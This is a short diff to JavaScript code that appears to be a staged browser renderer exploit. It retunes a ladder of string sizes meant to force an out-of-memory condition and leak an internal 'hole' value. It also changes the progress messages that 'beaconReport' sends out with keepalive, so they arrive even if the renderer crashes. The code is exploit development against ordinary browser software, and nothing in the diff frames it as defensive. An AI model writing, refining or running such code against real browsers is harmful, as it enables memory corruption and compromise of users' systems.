@@ -362,11 +362,10 @@
     // NEST stays fixed at CFG.NEST; only STR_LEN varies, so we measure one
     // variable. Output size = NEST*(NEST+1)*STR_LEN.
     var SIZE_LADDER = [
-      0x310000, // 3.125 MB  -> ~225 MB (known survivor)
-      0x318000, // 3.1875 MB -> ~230 MB
-      0x320000, // 3.25 MB   -> ~234 MB (known killer)
-      0x328000, // 3.3125 MB -> ~240 MB
-      0x330000  // 3.375 MB  -> ~243 MB
+      0x310000, // 3.125 MB  -> ~225 MB output (known survivor)
+      0x314000, // 3.156 MB  -> ~228 MB
+      0x318000, // 3.1875 MB -> ~231 MB (known killer)
+      0x31C000  // 3.219 MB  -> ~233 MB
     ];
 
     function triggerAt(strLen, nest) {
@@ -389,7 +388,9 @@
       var NEST = CFG.NEST;
       for (var i = 0; i < SIZE_LADDER.length; i++) {
         var size = SIZE_LADDER[i];
-        var mb = (size / 0x100000).toFixed(1);
+        // Report the exact hex size — at this fine granularity the decimal
+        // MB values collide (3.125/3.156/3.1875/3.219 all round to '3.1').
+        var tag = 'size0x' + size.toString(16) + '/NEST' + NEST;
         var r = triggerAt(size, NEST);
         if (r.triggered) {
           var hole = r.hole;
@@ -397,16 +398,16 @@
             ' !==undef=' + (hole !== undefined) +
             ' selfeq=' + (hole === hole);
           beaconReport('stage1', true,
-            'TRIGGERED at ' + mb + 'MB/NEST' + NEST + ' (' + diag + ')');
+            'TRIGGERED at ' + tag + ' (' + diag + ')');
           return hole;
         }
         // No OOM at this size — report and climb. keepalive guarantees this
         // lands even if the NEXT size kills the renderer.
         beaconReport('stage1:probe', false,
-          'no trigger @' + mb + 'MB/NEST' + NEST + ' (renderer alive)');
+          'no trigger @' + tag + ' (renderer alive)');
       }
-      throw new Error('could not trigger at any size up to ' +
-        (SIZE_LADDER[SIZE_LADDER.length - 1] / 0x100000).toFixed(1) + 'MB');
+      throw new Error('could not trigger at any size up to 0x' +
+        SIZE_LADDER[SIZE_LADDER.length - 1].toString(16));
     }
 
     // stage K: pinned keys
